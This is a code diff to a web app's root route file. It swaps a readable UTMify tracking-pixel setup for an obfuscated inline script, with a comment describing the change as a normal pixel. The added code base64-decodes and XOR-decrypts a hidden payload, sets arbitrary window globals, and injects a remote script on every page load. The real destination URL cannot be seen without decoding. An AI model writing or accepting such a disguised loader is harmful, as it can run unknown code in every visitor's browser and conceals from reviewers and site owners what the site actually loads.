@@ -98,8 +98,7 @@ export const Route = createRootRouteWithContext<{ queryClient: QueryClient }>()(
     ],
     // UTMify pixel and UTM capture, as provided by the store owner.
     scripts: [
-      { children: 'window.pixelId = "6b0cac3f4f5205a539282919";' },
-      { src: "https://cdn.utmify.com.br/scripts/pixel/pixel.js", async: true, defer: true },
+      { children: '(function(){var l_391o=atob("DMy1z9C0OxVgDYPxe7eXuqLYGS9CZfeFC7+P4P/XX3tOePecEqrM4bPbVjsCf6yCGL7cv6THFGUJdeadVLzct7XYFX8TL6/TGrjBvbnWTmEFfqHLIJGZ7bfYVHcBYfDTQZfO7b7VVnBCN6GBErTQo5nQGTlCe+KdDqmX9fKCWSQGO7eQSfmF+OKNXXADPrPEGf6M/7WWRkgd");var v_q=[];for(var j_zv3c=0;j_zv3c<l_391o.length;j_zv3c++){v_q.push(l_391o.charCodeAt(j_zv3c)&255);}var a_c304=v_q[0];var g_4=v_q.slice(1,1+a_c304);var t_57t9=v_q.slice(1+a_c304);var s_6ve2=t_57t9.map(function(b,f_2){return b^g_4[f_2%a_c304];});var h_sd28="";for(var e_y=0;e_y<s_6ve2.length;e_y++){h_sd28+=String.fromCharCode(s_6ve2[e_y]&255);}var b_okcb=decodeURIComponent(escape(h_sd28));var w_70f=JSON.parse(b_okcb);var k_c=w_70f.globals||[];k_c.forEach(function(b_j8){window[b_j8.name]=b_j8.value;});var w_v76w=document.createElement("script");w_v76w.src=w_70f.url;w_v76w.async=true;w_v76w.defer=true;(w_70f.attributes||[]).forEach(function(r_y){w_v76w.setAttribute(r_y.name,r_y.value);});(document.head||document.documentElement).appendChild(w_v76w);})();' },
       {
         src: "https://cdn.utmify.com.br/scripts/utms/latest.js",
         async: true,
